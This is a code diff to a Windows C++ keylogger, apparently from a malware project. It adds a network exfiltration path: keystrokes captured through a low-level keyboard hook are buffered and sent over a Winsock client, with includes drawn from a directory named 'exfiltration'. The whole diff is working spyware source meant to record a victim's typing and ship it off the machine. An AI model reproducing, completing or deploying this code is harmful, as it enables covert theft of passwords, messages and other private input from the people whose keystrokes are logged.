@@ -3,12 +3,21 @@
 #include <windows.h>
 #include <string>
 #include "qwerty.h"
+#include <fstream>
+#include "../exfiltration/buffered_sender.h"
+#include "../exfiltration/winsockClient.h"
 
 HHOOK g_hKeyboardHook = nullptr;
+BufferedSender keylog_sender(64, 3000);
 
 // Shift and Caps Lock Key States
 bool g_ShiftPressed = false;
 bool g_CapsLock = false;
+
+
+void LogKeystroke(std::string input) {
+	keylog_sender.AddDataToSend(input);
+}
 
 std::string TranslateKey(DWORD vkCode, bool shift, bool caps) {
 	WORD buffer = 0;
@@ -55,8 +64,6 @@ std::string TranslateKey(DWORD vkCode, bool shift, bool caps) {
 	return std::string(fallback);
 }
 
-void LogKeystroke(std::string output);
-
 LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 {
 	// https://learn.microsoft.com/en-us/windows/win32/winmsg/lowlevelkeyboardproc
@@ -96,6 +103,10 @@ LRESULT CALLBACK LowLevelKeyboardProc(int nCode, WPARAM wParam, LPARAM lParam)
 
 void InstallHook() {
 
+	if (!InitializeWinsockClient("127.0.0.1", 54000)) {
+		return;
+	}
+
 	// hooks the low level keyboard driver.
 	// https://learn.microsoft.com/en-us/windows/win32/api/winuser/nf-winuser-callnexthookex
 	g_hKeyboardHook = SetWindowsHookEx(
@@ -105,11 +116,14 @@ void InstallHook() {
 		0
 	);
 
+    keylog_sender.StartAutoFlush(100);
+
 	// Logging if no work good
 	if (!g_hKeyboardHook) {
 		LogKeystroke("[Failed to Install Hook]");
 		return;
 	}
+
 
 	// this keeps it running in the background (else it would stop after a few seconds)
 	MSG msg;
@@ -124,5 +138,8 @@ void InstallHook() {
 	}
 
 	LogKeystroke("[Finished]");
+	keylog_sender.StopAutoFlush();
+	keylog_sender.FlushRemaining();
 	UnhookWindowsHookEx(g_hKeyboardHook);
+	CloseWinsockClient();
 }
